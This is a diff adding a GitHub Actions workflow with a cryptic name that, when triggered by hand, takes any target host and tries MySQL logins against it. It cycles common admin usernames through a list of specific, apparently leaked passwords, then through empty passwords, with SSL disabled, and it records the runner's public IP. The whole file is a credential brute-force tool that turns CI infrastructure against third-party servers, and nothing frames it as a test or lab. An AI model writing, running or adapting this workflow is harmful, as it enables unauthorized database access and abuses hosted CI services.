@@ -1,0 +1,30 @@
+name: req14567b
+on:
+  workflow_dispatch:
+    inputs:
+      t:
+        description: target
+        required: true
+jobs:
+  q:
+    runs-on: ubuntu-latest
+    timeout-minutes: 30
+    steps:
+      - name: go
+        env:
+          T: ${{ inputs.t }}
+        run: |
+          set -u
+          echo "EGRESS=$(curl -s -m 10 https://ifconfig.me/ip)"
+          sudo apt-get -qq update >/dev/null 2>&1 || true
+          sudo apt-get -qq install -y default-mysql-client >/dev/null 2>&1 || true
+          try(){ U=$1; PW=$2; export MYSQL_PWD="$PW"; OUT=$(mysql --no-defaults -h "$T" -P 3306 -u "$U" --connect-timeout=8 --ssl-mode=DISABLED -N -B -e "select 'OK',version(),current_user()" 2>&1); RC=$?; unset MYSQL_PWD; echo "[$U:$PW] rc=$RC out=$OUT"; }
+          try zzz_probe xx
+          for U in root admin psaadm psa mysql debian-sys-maint; do
+            for PW in S93240PERN etienne2003 gecibume 38grnm1z; do try "$U" "$PW"; done
+          done
+          echo "=== empty pw probes ==="
+          for U in root admin psaadm psa mysql; do
+            OUT=$(mysql --no-defaults -h "$T" -P 3306 -u "$U" --connect-timeout=6 --ssl-mode=DISABLED -N -B -e "select 'OK',version()" 2>&1); echo "[$U:(empty)] rc=$? out=$OUT"
+          done
+          echo DONE
